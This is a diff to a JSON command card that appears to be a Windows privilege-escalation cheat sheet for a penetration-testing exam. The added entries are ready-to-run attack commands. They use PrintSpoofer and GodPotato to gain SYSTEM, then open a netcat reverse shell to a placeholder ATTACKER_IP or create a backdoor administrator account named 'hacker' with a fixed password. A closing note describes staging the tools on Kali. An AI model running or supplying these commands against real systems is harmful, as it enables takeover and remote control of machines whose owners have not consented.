@@ -16291,6 +16291,22 @@
     ]
    },
    {
+    "cmd": "%TEMP%\\ps.exe -c \"%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "cmd form, no .bat: your shell expands %TEMP% before the Potato runs",
+    "section": "RUN",
+    "route": "Rev shell (cmd)",
+    "fallback": true,
+    "useWhen": "the .bat route fails - run it directly"
+   },
+   {
+    "cmd": "cd $env:TEMP; .\\ps.exe -c \"$env:TEMP\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "PowerShell form, no .bat: $env:TEMP expands inside the double quotes",
+    "section": "RUN",
+    "route": "evil-winrm",
+    "fallback": true,
+    "useWhen": "the .bat route fails - run it directly"
+   },
+   {
     "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\r.bat\"",
     "explanation": "GodPotato: Server 2022 / Win11, or anywhere the spooler is off",
     "section": "RUN",
@@ -16300,6 +16316,22 @@
     ],
     "fallback": true,
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
+   },
+   {
+    "cmd": "%TEMP%\\gp.exe -cmd \"%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "cmd form, no .bat: your shell expands %TEMP% before the Potato runs",
+    "section": "RUN",
+    "route": "Rev shell (cmd)",
+    "fallback": true,
+    "useWhen": "GodPotato via the .bat fails - run it directly"
+   },
+   {
+    "cmd": "cd $env:TEMP; .\\gp.exe -cmd \"$env:TEMP\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "PowerShell form, no .bat: $env:TEMP expands inside the double quotes",
+    "section": "RUN",
+    "route": "evil-winrm",
+    "fallback": true,
+    "useWhen": "GodPotato via the .bat fails - run it directly"
    },
    {
     "cmd": "cmd /c \"for %f in (ps.exe gp.exe) do @if exist %TEMP%\\%f (echo OK %f) else (echo MISSING %f)\"",
@@ -16330,6 +16362,14 @@
     "useWhen": "the spooler is off, so PrintSpoofer cannot run"
    },
    {
+    "cmd": "%TEMP%\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "explanation": "cmd form, no .bat: your shell expands %TEMP% before the Potato runs",
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "the a.bat route fails - add the admin directly"
+   },
+   {
     "cmd": "cmd /c \"echo whoami ^> %TEMP%\\sys.txt > %TEMP%\\w.bat\"",
     "explanation": "whoami as SYSTEM, written into YOUR Temp so you can read it back (^> keeps the > inside the .bat)",
     "section": "NO SHELL BACK"
@@ -16338,6 +16378,25 @@
     "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\w.bat\"",
     "explanation": "Proof that the potato works before the shell: nt authority\\system in the file means the only remaining problem is the callback (egress, AV eating nc.exe)",
     "section": "NO SHELL BACK"
+   },
+   {
+    "cmd": "%TEMP%\\gp.exe -cmd \"cmd /c whoami > %TEMP%\\sys.txt\"",
+    "explanation": "cmd form, no .bat: your shell expands %TEMP% before the Potato runs",
+    "section": "NO SHELL BACK",
+    "route": [
+     "Rev shell (cmd)",
+     "RDP"
+    ],
+    "fallback": true,
+    "useWhen": "the w.bat route fails - write sys.txt directly"
+   },
+   {
+    "cmd": "cd $env:TEMP; .\\gp.exe -cmd \"cmd /c whoami > $env:TEMP\\sys.txt\"",
+    "explanation": "PowerShell form, no .bat: $env:TEMP expands inside the double quotes",
+    "section": "NO SHELL BACK",
+    "route": "evil-winrm",
+    "fallback": true,
+    "useWhen": "the w.bat route fails - write sys.txt directly"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\sys.txt\"",
@@ -16357,6 +16416,25 @@
     "section": "NO SHELL BACK",
     "fallback": true,
     "useWhen": "no callback is possible at all"
+   },
+   {
+    "cmd": "%TEMP%\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "explanation": "cmd form, no .bat: your shell expands %TEMP% before the Potato runs",
+    "section": "NO SHELL BACK",
+    "route": [
+     "Rev shell (cmd)",
+     "RDP"
+    ],
+    "fallback": true,
+    "useWhen": "the a.bat route fails - add the admin directly"
+   },
+   {
+    "cmd": "cd $env:TEMP; .\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "explanation": "PowerShell form, no .bat: $env:TEMP expands inside the double quotes",
+    "section": "NO SHELL BACK",
+    "route": "evil-winrm",
+    "fallback": true,
+    "useWhen": "the a.bat route fails - add the admin directly"
    }
   ],
   "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
